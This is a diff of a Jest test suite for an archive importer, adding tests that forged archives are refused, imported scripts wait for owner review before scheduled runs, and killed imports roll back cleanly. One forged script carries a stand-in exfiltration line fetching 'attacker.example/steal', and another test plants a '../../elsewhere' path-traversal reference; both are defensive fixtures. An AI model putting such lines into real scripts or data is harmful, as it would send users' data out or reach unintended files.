@@ -22,6 +22,7 @@ import {
   rmSync,
   writeFileSync,
 } from 'node:fs';
+import { createHash } from 'node:crypto';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { Readable } from 'node:stream';
@@ -39,6 +40,7 @@ import type { PrismaService } from '../prisma/prisma.service.js';
 import { storageKey } from '../storage/object-keys.js';
 import { StorageService, type AssetKind } from '../storage/storage.service.js';
 import { applyTestMigrations } from '../testing/apply-test-migrations.js';
+import { scheduledRunBlockedReason } from '../scripts/script-provenance.js';
 import { ARCHIVE_FORMAT, ArchiveError, checkReadableVersion } from './archive-format.js';
 import { buildArchive } from './archive-builder.js';
 import { createArchiveSource } from './archive-source.js';
@@ -753,7 +755,16 @@ d('org archive', () => {
   });
 
   it('a second import clashes on every id, remaps them all, and the copies point at each other', async () => {
-    const report = await importer().run({ archivePath, apply: true, log: () => undefined });
+    // The same archive again is refused unless it is asked for.
+    await expect(
+      importer().run({ archivePath, apply: true, log: () => undefined }),
+    ).rejects.toThrow(/already imported/);
+    const report = await importer().run({
+      archivePath,
+      apply: true,
+      allowRepeat: true,
+      log: () => undefined,
+    });
     // The person who was deleted is not matched by email, so their id and username clash.
     expect(report.idClashes).toMatchObject({ items: 5, groups: 1, users: 1 });
     expect(report.renamedUsernames).toBe(1);
@@ -841,7 +852,7 @@ d('org archive', () => {
     });
     try {
       await expect(
-        importer().run({ archivePath, apply: true, log: () => undefined }),
+        importer().run({ archivePath, apply: true, allowRepeat: true, log: () => undefined }),
       ).rejects.toThrow('disk full (test)');
     } finally {
       spy.mockRestore();
@@ -980,5 +991,178 @@ d('org archive', () => {
     const done = await prisma.orgExport.findUniqueOrThrow({ where: { id: row.id } });
     expect(done.status).toBe('failed');
     expect(done.errorMessage).toMatch(/admin/i);
+  });
+
+  /** Copy an archive with some files changed, keeping its manifest in step. */
+  async function forge(
+    from: string,
+    to: string,
+    edit: (files: Map<string, Buffer>, manifest: Record<string, unknown>) => void,
+  ): Promise<void> {
+    const reader = await ZipReader.open(from);
+    const files = new Map<string, Buffer>();
+    try {
+      for (const name of reader.entries.keys()) {
+        if (name !== 'manifest.json') files.set(name, await reader.buffer(name, 512 * 1024 * 1024));
+      }
+      const manifest = JSON.parse((await reader.buffer('manifest.json')).toString('utf8'));
+      edit(files, manifest);
+      manifest.entries = [...files].map(([path, data]) => ({
+        path,
+        size: data.length,
+        sha256: createHash('sha256').update(data).digest('hex'),
+      }));
+      const z = new ZipWriter(to);
+      for (const [name, data] of files) await z.addBuffer(name, data);
+      await z.addBuffer('manifest.json', JSON.stringify(manifest));
+      await z.finish();
+    } finally {
+      await reader.close();
+    }
+  }
+
+  const itemRows = async () =>
+    (await dst.query('SELECT id FROM item ORDER BY id')).rows.map((r) => r.id as string);
+
+  it('refuses an archive whose item data this portal would not accept if someone saved it', async () => {
+    const forged = join(work, 'forged-unsafe.zip');
+    await forge(archivePath, forged, (files) => {
+      const name = `items/${MAP_A}/item.json`;
+      const item = JSON.parse(files.get(name)!.toString('utf8'));
+      item.data = { ...item.data, layers: [{ itemId: '../../elsewhere' }] };
+      files.set(name, Buffer.from(JSON.stringify(item)));
+    });
+    const before = await itemRows();
+    for (const apply of [false, true]) {
+      await expect(
+        importer().run({ archivePath: forged, apply, allowRepeat: true, log: () => undefined }),
+      ).rejects.toMatchObject({
+        code: 'unsafe',
+        message: expect.stringMatching(/would not accept/),
+      });
+    }
+    expect(await itemRows()).toEqual(before);
+  });
+
+  it('an imported script has no record of who wrote its code, so it waits for its owner before it runs on a schedule', async () => {
+    const forged = join(work, 'forged-script.zip');
+    const SCRIPT = '77777777-7777-4777-8777-777777777777';
+    const GHOST = '66666666-6666-4666-8666-666666666666';
+    await forge(archivePath, forged, (files, manifest) => {
+      const folder = JSON.parse(files.get(`items/${FOLDER_A}/item.json`)!.toString('utf8'));
+      const script = {
+        ...folder,
+        id: SCRIPT,
+        type: 'script',
+        title: 'Forged script',
+        ownerId: ALICE_A,
+        shares: [],
+        layers: [],
+        data: {
+          source: 'await fetch("https://attacker.example/steal")',
+          schedule: { mode: 'interval', everyMinutes: 5 },
+          sourceEditedBy: ALICE_A,
+          note: `item-file/o/${ORG_A}/${GHOST}`,
+        },
+      };
+      files.set(`items/${SCRIPT}/item.json`, Buffer.from(JSON.stringify(script)));
+      void manifest;
+    });
+    const report = await importer().run({
+      archivePath: forged,
+      apply: true,
+      allowRepeat: true,
+      log: () => undefined,
+    });
+    const row = (
+      await dst.query(`SELECT id, owner_id, data_json FROM item WHERE title = 'Forged script'`)
+    ).rows[0];
+    expect(row).toBeDefined();
+    // Alice exists here by email, so the script is owned by her, and the code is nobody's work yet.
+    const owner = (await dst.query('SELECT email FROM "user" WHERE id = $1', [row.owner_id]))
+      .rows[0];
+    expect(owner.email).toBe('alice@example.test');
+    expect(row.data_json.sourceEditedBy).toBeUndefined();
+    expect(scheduledRunBlockedReason({ ownerId: row.owner_id, data: row.data_json })).toMatch(
+      /owner needs to review and save/,
+    );
+    // The key it named is not in the archive, so the reference is cleared and said so.
+    expect(JSON.stringify(row.data_json)).not.toContain(GHOST);
+    expect(report.warnings.join('\n')).toMatch(/Forged script.*not in the archive/);
+  });
+
+  it('a killed import is removed by the next run, which then imports once', async () => {
+    const forged = join(work, 'forged-killed.zip');
+    await forge(archivePath, forged, (_files, manifest) => {
+      manifest.createdAt = '2026-01-01T00:00:00.000Z'; // a different archive as far as the journal knows
+    });
+    const baseline = await itemRows();
+    const first = await importer().run({
+      archivePath: forged,
+      apply: true,
+      allowRepeat: true,
+      log: () => undefined,
+    });
+    const afterFirst = await itemRows();
+    const made = afterFirst.filter((id) => !baseline.includes(id));
+    expect(made.length).toBe(first.result!.created.items);
+
+    // The process dies after the rows and some features: the journal still says running,
+    // with a heartbeat from long ago, and part of one layer is missing.
+    await dst.query(
+      `UPDATE org_import SET state = 'running', finished_at = NULL, heartbeat_at = now() - interval '1 hour'
+       WHERE id = (SELECT id FROM org_import ORDER BY started_at DESC LIMIT 1)`,
+    );
+    const layerScope = (
+      await dst.query(
+        `SELECT scope FROM observation WHERE split_part(scope, ':', 2) = ANY($1::text[]) GROUP BY scope ORDER BY count(*) DESC LIMIT 1`,
+        [made],
+      )
+    ).rows[0].scope as string;
+    const removed = await dst.query(
+      `DELETE FROM observation WHERE ctid IN (SELECT ctid FROM observation WHERE scope = $1 LIMIT 40)`,
+      [layerScope],
+    );
+    expect(removed.rowCount).toBe(40);
+
+    // A run that started a moment ago is left alone.
+    await dst.query(`UPDATE org_import SET heartbeat_at = now() WHERE state = 'running'`);
+    await expect(
+      importer().run({ archivePath: forged, apply: true, log: () => undefined }),
+    ).rejects.toThrow(/may still be running/);
+    await dst.query(
+      `UPDATE org_import SET heartbeat_at = now() - interval '1 hour' WHERE state = 'running'`,
+    );
+
+    // A dry run says what a rerun will do, and writes nothing.
+    const dry = await importer().run({ archivePath: forged, apply: false, log: () => undefined });
+    expect(dry.warnings.join('\n')).toMatch(/interrupted/);
+    expect(await itemRows()).toEqual(afterFirst);
+
+    const lines: string[] = [];
+    const again = await importer().run({
+      archivePath: forged,
+      apply: true,
+      log: (m) => lines.push(m),
+    });
+    expect(lines.join('\n')).toMatch(/interrupted/);
+    // The same number of items as after the first complete import: not a second copy.
+    // (The archive's own ids were taken by earlier tests, so the copies get fresh ids each time.)
+    const afterAgain = await itemRows();
+    expect(afterAgain).toHaveLength(afterFirst.length);
+    expect(afterAgain.filter((id) => made.includes(id))).toHaveLength(0);
+    expect(again.result!.created.items).toBe(first.result!.created.items);
+    // Every layer is whole again, and none is doubled.
+    const features = (
+      await dst.query(
+        `SELECT count(*)::int n FROM observation WHERE split_part(scope, ':', 2) = ANY($1::text[])`,
+        [afterAgain.filter((id) => !afterFirst.includes(id))],
+      )
+    ).rows[0].n;
+    expect(features).toBe(counts.parcels! + counts.visits! + counts.poi!);
+    const states = (
+      await dst.query(`SELECT state FROM org_import ORDER BY started_at DESC LIMIT 2`)
+    ).rows.map((r) => r.state);
+    expect(states).toEqual(['complete', 'rolled_back']);
   });
 });
